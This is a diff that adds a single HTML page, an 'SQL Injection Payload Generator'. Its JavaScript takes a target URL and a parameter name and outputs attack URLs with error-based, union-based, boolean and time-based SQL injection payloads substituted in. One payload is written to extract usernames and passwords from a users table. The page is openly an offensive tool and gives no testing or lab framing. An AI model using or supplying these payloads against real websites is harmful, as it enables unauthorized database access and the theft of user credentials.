@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>SQL Injection Payload Generator</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      padding: 20px;
+      background-color: pink;
+      /* background-image: url(); */
+      color: #ffffff;
+    }
+    input, button, textarea {
+      width: 100%;
+      padding: 10px;
+      margin: 10px 0;
+      border-radius: 6px;
+      border: none;
+    }
+    button {
+      background-color: #1e88e5;
+      color: white;
+      font-weight: bold;
+      cursor: pointer;
+    }
+    button:hover {
+      background-color: #1565c0;
+    }
+    textarea {
+      height: 250px;
+      background: white;
+      color: black;
+      font-family: monospace;
+    }
+  </style>
+</head>
+<body>
+
+<h1>SQL Injection Payload Generator</h1>
+
+<input type="text" id="targetUrl" placeholder="Enter URL (e.g. http://test.com/page.php?id=1)">
+<input type="text" id="param" placeholder="Enter vulnerable parameter (e.g. id)">
+<button onclick="generatePayloads()">Generate Payloads</button>
+
+<textarea id="output" readonly></textarea>
+
+<script>
+const payloads = {
+  error_based: ["' OR 1=1--", "' AND 1=0--", "' ORDER BY 100--"],
+  union_based: ["' UNION SELECT NULL, NULL--", "' UNION SELECT username, password FROM users--"],
+  boolean_based: ["' AND 1=1--", "' AND 1=2--"],
+  time_based: ["' AND SLEEP(5)--", "'; WAITFOR DELAY '00:00:05'--"]
+};
+
+function generatePayloads() {
+  const urlInput = document.getElementById("targetUrl").value.trim();
+  const param = document.getElementById("param").value.trim();
+  const output = document.getElementById("output");
+
+  if (!urlInput.includes('?') || !param) {
+    output.value = "⚠️ Invalid input: URL must contain query and parameter name.";
+    return;
+  }
+
+  const [base, queryStr] = urlInput.split('?');
+  const query = new URLSearchParams(queryStr);
+
+  if (!query.has(param)) {
+    output.value = `⚠️ Parameter "${param}" not found in URL.`;
+    return;
+  }
+
+  let results = '';
+  for (const [type, items] of Object.entries(payloads)) {
+    results += `--- ${type.toUpperCase()} ---\n`;
+    for (const payload of items) {
+      const tempQuery = new URLSearchParams(query.toString());
+      tempQuery.set(param, payload);
+      results += `${base}?${tempQuery.toString()}\n`;
+    }
+    results += '\n';
+  }
+
+  output.value = results;
+}
+</script>
+
+</body>
+</html>
